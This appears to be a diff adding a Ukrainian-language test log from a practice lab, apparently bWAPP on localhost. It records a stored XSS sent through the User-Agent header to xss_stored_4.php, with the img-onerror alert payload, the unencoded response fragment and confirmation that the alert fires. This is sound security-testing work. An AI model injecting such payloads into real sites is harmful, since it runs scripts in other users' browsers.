@@ -1,0 +1,8 @@
+# V7 — Stored XSS через User-Agent — xss_stored_4.php
+Cookie: security_level=0; PHPSESSID=<сесія bee>
+Запит: GET /xss_stored_4.php
+Заголовки: {"User-Agent": "<img src=x onerror=alert('V7_UA')>"}
+HTTP 200
+Фрагмент відповіді: -11 15:16:46</td> <td align="center">127.0.0.1</td> <td><img src=x onerror=alert('V7_UA')></td> </tr> <tr height="40"> <td align="center">2
+Payload у відповіді без кодування: ТАК
+alert() у браузері: ТАК — V7_UA
